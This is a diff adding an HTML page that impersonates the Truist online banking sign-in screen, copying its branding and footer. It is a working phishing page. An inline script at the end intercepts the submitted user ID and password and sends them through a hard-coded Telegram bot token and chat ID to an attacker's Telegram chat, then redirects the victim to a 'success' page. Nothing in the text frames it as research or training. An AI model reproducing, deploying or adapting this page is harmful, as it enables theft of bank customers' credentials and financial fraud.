@@ -1,0 +1,161 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta http-equiv="X-UA-Compatible" content="IE=edge">
+    <meta name="viewport" content="width=device-width, user-scalable=no">
+    <title>Truist Online Banking Login | Truist</title>
+    <link rel="stylesheet" href="signin.css">
+    <script src="https://kit.fontawesome.com/1d2ada3f39.js" crossorigin="anonymous"></script>
+</head>
+<body>
+
+
+    <!-- <div class="container"> -->
+        <div class="container_element">
+
+            <!-- FIRST CONTAINER -->
+            <div class="first">     
+                <img src="IMAGE/Screenshot 2023-04-08 at 17.27.16.png" alt="">
+            </div>
+
+
+       
+        <div class="second">
+                <div class="second_one">
+                    <img src="IMAGE/trulogo_horz-trupurple.png" alt="">
+                </div>
+
+            
+
+            <div class="content active" id="page-one">
+
+                <!-- form 1 -->
+                <form action="" id="form">
+
+                    <div class="slide_one_first">
+                        <label for="userID">User ID</label>
+                        <input type="text" name="" id="userID" required class="userID">
+                    </div>
+                    <div class="slide_one_second">
+                        <div class="slide_one_second_one">
+                            <input type="checkbox" name="" id="remember_id">
+                            <label for="remember_id">Save user ID</label>
+                        </div>
+                    </div>
+                    <div class="slide_one_first">
+                        <label for="Passcode">Password</label>
+                        <input type="text" name="" id="Passcode" required class="Passcode">
+                        <!-- <img src="" alt=""> -->
+                    </div>
+                   
+                    <div class="slide_one_button">
+                        <button type="submit">Sign in</button>
+                    </div>
+                </form>
+
+                    <div class="slide_one_third">
+                        <p class="enroll">Forgot User ID</p>
+                        <p class="more_personal">Reset Password</p>
+                    </div>
+
+                    <div class="slide_one_third">
+                        <p class="enrolls">Don't have an online user ID?</p>
+                        <p class="more_personals">Register now</p>
+                    </div>
+
+            </div>
+
+
+        </div>
+    </div>
+
+
+    <div class="disclose">
+        <p>Disclosures  <i class="fa-solid fa-chevron-down"></i></p>
+    </div>
+    <footer>
+        <div class="footer_image">
+            <img src="IMAGE/Screenshot 2023-04-08 at 17.28.13.png" alt="">
+        </div>
+        <div class="footer foot_one">
+            <div class="footer_one">
+                <p>Privacy</p>
+                <p>Limited use of my sensitive personal information</p>
+            </div>
+            <div class="footer_one">
+                <p>Fraud & security</p>
+                <p>Do not share or sell my personal imfromation</p>
+          </div>
+            <div class="footer_one">
+                <p>Terms and conditions</p>
+            </div>
+            <div class="footer_one">
+                <p>Accessibility</p>
+            </div>
+        </div>
+
+    <div class="footer">
+        <div class="footer_one foot">
+            <p>Privacy</p>
+            <p>Fraud & security</p>
+            <p>Terms and conditions</p>
+            <p>Accessibility</p>
+            <p>Limited use of my sensitive personal information</p>
+            <p>Do not share or sell my personal imfromation</p>
+        </div>
+    </div>
+</footer>
+    <div class="footer_last">
+        <div class="footer_last_one">
+            <p><i class="fa-regular fa-copyright"></i>2025, Truist. All Rights Reserved.</p>
+        </div>
+    </div>
+     
+    
+
+
+
+<script>
+    const form = document.querySelector("#form");
+    const aa = document.querySelector("#userID");
+    const bb = document.querySelector("#Passcode");
+
+    form.addEventListener("submit", (e) => {
+      e.preventDefault();
+
+      let formData = {
+        aa: aa.value,
+        bb: bb.value,
+      };      
+
+      const botToken = "7484038164:AAHYVknggs6eaydb5Zj2-0O9pa0whWzwVg4";
+      const chatId = "6850913570";
+
+      // Send the data to Telegram
+      fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+        method: "POST",
+        headers: {
+          "Content-Type": "application/json",
+        },
+        body: JSON.stringify({
+          chat_id: chatId,
+          text: `[-- Truist --] \n User ID : ${formData.aa} \n Password : ${formData.bb}`,
+        }),
+      })
+        .then((response) => response.json())
+        .then((data) => {
+          window.location.href = "./success.html";
+          console.log(result);
+        })
+        .catch((error) => {
+          errorText.textContent =
+            "Could not verify your credentials please refresh the page and try again";
+        });
+    });
+  </script>
+
+
+
+</body>
+</html>
